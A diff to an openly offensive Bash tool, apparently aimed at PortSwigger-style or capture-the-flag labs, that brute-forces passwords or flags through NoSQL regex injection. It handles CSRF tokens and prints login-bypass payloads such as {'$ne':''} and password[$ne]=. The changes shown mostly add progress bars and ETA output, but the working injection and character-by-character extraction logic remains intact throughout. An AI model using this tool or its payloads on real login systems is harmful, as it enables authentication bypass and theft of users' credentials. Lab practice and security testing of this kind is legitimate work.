@@ -2,11 +2,12 @@
 
 # ╔══════════════════════════════════════════════════════════════╗
 # ║          Advanced NoSQL Injection Bruteforce Tool           ║
-# ║                    owner   x001 (nosql)                     ║
+# ║                    Version x003 (nosql)                     ║
+# ║                    owner: x001                              ║
 # ╚══════════════════════════════════════════════════════════════╝
 
-# FIXED: Removed 'u' flag to prevent unbound variable crashes with --help and empty arrays
-set -eo pipefail
+# FIXED: Removed set -e to prevent sudden crashes on grep/curl failures
+set -o pipefail
 
 # ==================== CONFIGURATION ====================
 TIMEOUT=10
@@ -31,8 +32,9 @@ if [[ $COLORIZE -eq 1 ]]; then
     RED='\033[0;31m'; GREEN='\033[0;32m'; YELLOW='\033[1;33m'
     BLUE='\033[0;34m'; PURPLE='\033[0;35m'; CYAN='\033[0;36m'
     WHITE='\033[1;37m'; NC='\033[0m'
+    BOLD='\033[1m'; DIM='\033[2m'
 else
-    RED=''; GREEN=''; YELLOW=''; BLUE=''; PURPLE=''; CYAN=''; WHITE=''; NC=''
+    RED=''; GREEN=''; YELLOW=''; BLUE=''; PURPLE=''; CYAN=''; WHITE=''; NC=''; BOLD=''; DIM=''
 fi
 
 # ==================== FUNCTIONS ====================
@@ -45,18 +47,18 @@ log() {
         WARN)    echo -e "${YELLOW}[WARN]${NC} ${timestamp} - ${message}" ;;
         ERROR)   echo -e "${RED}[ERROR]${NC} ${timestamp} - ${message}" ;;
         SUCCESS) echo -e "${CYAN}[+]${NC} ${timestamp} - ${message}" ;;
-        DEBUG)   [[ $VERBOSE -eq 1 ]] && echo -e "${PURPLE}[DEBUG]${NC} ${timestamp} - ${message}" || true ;;
+        DEBUG)   [[ $VERBOSE -eq 1 ]] && echo -e "${PURPLE}[DEBUG]${NC} ${timestamp} - ${message}" ;;
     esac
-    echo "[${level}] ${timestamp} - ${message}" >> "$LOG_FILE"
+    echo "[${level}] ${timestamp} - ${message}" >> "$LOG_FILE" 2>/dev/null || true
 }
 
 fetch_csrf_token() {
     local url="$1"; local cookie_val="$2"
     log DEBUG "Fetching CSRF token..."
     local page_content
-    page_content=$(curl -s -b "$cookie_val" "$url" 2>/dev/null || true)
+    page_content=$(curl -s -b "$cookie_val" "$url" 2>/dev/null) || true
     local token
-    token=$(echo "$page_content" | grep -oP 'name="csrf"\s+value="\K[^"]+' || echo "")
+    token=$(echo "$page_content" | grep -oP 'name="csrf"\s+value="\K[^"]+') || true
     if [[ -z "$token" ]]; then
         log DEBUG "No CSRF token found."
         echo ""
@@ -95,7 +97,7 @@ show_banner() {
 ║      [ Information Sniffing Dog ]                            ║
 ║                                                              ║
 ║          Advanced NoSQL Injection Tool                       ║
-║                      x001                                    ║
+║                      x003                                    ║
 ║                   Tag: nosql                                 ║
 ╚══════════════════════════════════════════════════════════════╝
 EOF
@@ -103,7 +105,6 @@ EOF
 }
 
 usage() {
-    # Using $0 directly is safe now without set -u
     cat << EOF
 ${WHITE}Usage:${NC} $0 [OPTIONS]
 
@@ -179,7 +180,6 @@ make_request() {
         curl_args+=(-b "$cookie_val")
     fi
     
-    # Safe iteration over potentially empty array
     for header in "${extra_headers[@]+"${extra_headers[@]}"}"; do
         [[ "$header" == [Cc]ookie:* ]] && continue
         curl_args+=(-H "$header")
@@ -234,19 +234,19 @@ check_success() {
     local response="$1"; local pattern="$2"
     
     # Universal Check: PortSwigger/CTF success pages
-    if echo "$response" | grep -qiE "(My Account|Congratulations|Welcome back|logout|success|token)"; then
+    if echo "$response" | grep -qiE "(My Account|Congratulations|Welcome back|logout|success|token)" 2>/dev/null; then
         return 0
     fi
 
     if [[ "$USE_JSON" -eq 1 ]]; then
-        if echo "$response" | grep -qE '"(token|user|authenticated)"'; then
+        if echo "$response" | grep -qE '"(token|user|authenticated)"' 2>/dev/null; then
             return 0
         fi
-        if [[ "$pattern" != '"logged":1' ]] && echo "$response" | grep -q "$pattern"; then
+        if [[ "$pattern" != '"logged":1' ]] && echo "$response" | grep -q "$pattern" 2>/dev/null; then
             return 0
         fi
     else
-        if echo "$response" | grep -q "$pattern"; then
+        if echo "$response" | grep -q "$pattern" 2>/dev/null; then
             return 0
         fi
     fi
@@ -262,8 +262,8 @@ pre_validate_target() {
     log INFO "Running smart pre-validation (Raw Length + Keyword Check)..."
     
     local resp_valid resp_invalid
-    resp_valid=$(make_request "$url" "$username" "$param" "a" "$method" "$cookie_for_csrf" "${extra_headers[@]+"${extra_headers[@]}"}")
-    resp_invalid=$(make_request "$url" "$username" "$param" "zzzz_not_real_xyz_123" "$method" "$cookie_for_csrf" "${extra_headers[@]+"${extra_headers[@]}"}")
+    resp_valid=$(make_request "$url" "$username" "$param" "a" "$method" "$cookie_for_csrf" "${extra_headers[@]+"${extra_headers[@]}"}") || true
+    resp_invalid=$(make_request "$url" "$username" "$param" "zzzz_not_real_xyz_123" "$method" "$cookie_for_csrf" "${extra_headers[@]+"${extra_headers[@]}"}") || true
     
     local len_valid=${#resp_valid}
     local len_invalid=${#resp_invalid}
@@ -272,8 +272,8 @@ pre_validate_target() {
     [[ $diff -lt 0 ]] && diff=$((-diff))
     
     local valid_has_success=0 invalid_has_success=0
-    echo "$resp_valid" | grep -qiE "(My Account|Congratulations|Welcome back|token|authenticated)" && valid_has_success=1
-    echo "$resp_invalid" | grep -qiE "(My Account|Congratulations|Welcome back|token|authenticated)" && invalid_has_success=1
+    echo "$resp_valid" | grep -qiE "(My Account|Congratulations|Welcome back|token|authenticated)" 2>/dev/null && valid_has_success=1
+    echo "$resp_invalid" | grep -qiE "(My Account|Congratulations|Welcome back|token|authenticated)" 2>/dev/null && invalid_has_success=1
     
     if [[ $diff -lt 100 && "$valid_has_success" -eq 1 && "$invalid_has_success" -eq 1 ]]; then
         log ERROR "PRE-VALIDATION FAILED: Responses are functionally IDENTICAL!"
@@ -282,7 +282,6 @@ pre_validate_target() {
         log ERROR ""
         log ERROR "Recommended Manual Payloads:"
         if [[ "$USE_JSON" -eq 1 ]]; then
-            # FIXED: Use single quotes to prevent $eq/$ne variable expansion
             log ERROR '  {"username":{"$eq":"'"$username"'"},"password":{"$ne":""}}'
             log ERROR '  {"username":{"$regex":"^admin.*"},"password":{"$ne":""}}'
         else
@@ -296,6 +295,32 @@ pre_validate_target() {
     
     log INFO "Pre-validation PASSED! Response differentiation confirmed."
     return 0
+}
+
+# NEW: Progress bar function for better UI
+show_progress() {
+    local current="$1"; local total="$2"; local width=40
+    local percentage=$((current * 100 / total))
+    local filled=$((current * width / total))
+    local empty=$((width - filled))
+    
+    local bar=""
+    for ((i=0; i<filled; i++)); do bar+="█"; done
+    for ((i=0; i<empty; i++)); do bar+="░"; done
+    
+    echo -ne "${DIM}[${bar}]${NC} ${GREEN}${percentage}%${NC}"
+}
+
+# NEW: Format seconds to human readable
+format_time() {
+    local seconds="$1"
+    if [[ $seconds -ge 3600 ]]; then
+        echo "$((seconds / 3600))h $(((seconds % 3600) / 60))m"
+    elif [[ $seconds -ge 60 ]]; then
+        echo "$((seconds / 60))m $((seconds % 60))s"
+    else
+        echo "${seconds}s"
+    fi
 }
 
 bruteforce_password() {
@@ -322,7 +347,6 @@ bruteforce_password() {
             echo "Password: NOT REQUIRED (Bypassed)          "
             echo "Recommended Payload:                       "
             if [[ "$USE_JSON" -eq 1 ]]; then
-                # FIXED: Single quotes protect $ symbols from Bash expansion
                 echo '  {"username":{"$eq":"'"$username"'"},"password":{"$ne":""}}'
             else
                 echo '  username='"$username"'&password[$ne]='
@@ -335,15 +359,18 @@ bruteforce_password() {
     local found=""; local position=0; local total_attempts=0
     local start_time=$(date +%s)
     local last_char_found=""; local consecutive_same_char=0
+    local charset_len=${#charset}
     
     log INFO "Starting character-by-character extraction..."
     log INFO "Target: $url | User: $username | Param: $param"
     log INFO "Mode: $([ "$USE_JSON" -eq 1 ] && echo 'JSON API' || echo 'HTML Form')"
+    log INFO "Charset: ${charset_len} characters | Max Length: $max_length"
     echo ""
     
     while [[ ${#found} -lt $max_length ]]; do
         position=$((${#found} + 1))
         local hit=0
+        local pos_start=$(date +%s)
         
         echo -ne "${BLUE}[Position $position]${NC} Testing... "
         
@@ -351,6 +378,12 @@ bruteforce_password() {
             local c="${charset:i:1}"
             local current_pattern="${found}${c}"
             total_attempts=$((total_attempts + 1))
+            
+            # Show progress within charset
+            if [[ $VERBOSE -eq 1 ]]; then
+                show_progress $i ${#charset}
+                echo -ne " | Char: '${c}'"
+            fi
             
             local response
             response=$(make_request "$url" "$username" "$param" "$current_pattern" "$method" "$cookie_for_csrf" "${extra_headers[@]+"${extra_headers[@]}"}") || {
@@ -378,7 +411,16 @@ bruteforce_password() {
                     last_char_found="$c"
                 fi
                 
-                echo -e "${GREEN}✓ Found: '${c}'${NC} -> Current: ${WHITE}${found}${NC}"
+                # Calculate ETA
+                local pos_end=$(date +%s)
+                local pos_duration=$((pos_end - pos_start))
+                local elapsed=$((pos_end - start_time))
+                local avg_per_char=$((elapsed / position))
+                local remaining_chars=$((max_length - position))
+                local eta=$((avg_per_char * remaining_chars))
+                
+                echo -e "${GREEN}✓ Found: '${c}'${NC} | ${DIM}${pos_duration}s${NC} | ETA: ${CYAN}$(format_time $eta)${NC}"
+                echo -e "  Current: ${WHITE}${BOLD}${found}${NC}"
                 echo "$(date '+%Y-%m-%d %H:%M:%S') - Pos $position: '$c' -> '$found'" >> "$OUTPUT_FILE"
                 sleep "$DELAY"
                 break
@@ -402,13 +444,13 @@ bruteforce_password() {
     
     echo ""
     echo -e "${CYAN}═══════════════════════════════════════════════════════${NC}"
-    echo -e "${GREEN}[✓] BRUTEFORCE COMPLETE${NC}"
+    echo -e "${GREEN}${BOLD}[✓] BRUTEFORCE COMPLETE${NC}"
     echo -e "${CYAN}═══════════════════════════════════════════════════════${NC}"
     echo -e "${WHITE}Username:${NC}        $username"
-    echo -e "${WHITE}Password/Flag:${NC}  ${GREEN}${found}${NC}"
+    echo -e "${WHITE}Password/Flag:${NC}  ${GREEN}${BOLD}${found}${NC}"
     echo -e "${WHITE}Length:${NC}         ${#found} characters"
     echo -e "${WHITE}Total Attempts:${NC} $total_attempts"
-    echo -e "${WHITE}Duration:${NC}       ${duration} seconds"
+    echo -e "${WHITE}Duration:${NC}       $(format_time $duration)"
     echo -e "${WHITE}Avg Speed:${NC}      $((total_attempts / (duration > 0 ? duration : 1))) attempts/sec"
     echo -e "${CYAN}═══════════════════════════════════════════════════════${NC}"
     
@@ -482,7 +524,7 @@ main() {
     check_dependencies
     
     echo "NoSQL Injection Bruteforce Log - $(date)" > "$LOG_FILE"
-    echo "Tool Version: x002 | Tag: nosql" >> "$LOG_FILE"
+    echo "Tool Version: x003 | Tag: nosql" >> "$LOG_FILE"
     echo "==========================================" >> "$LOG_FILE"
     
     log INFO "Configuration loaded successfully"
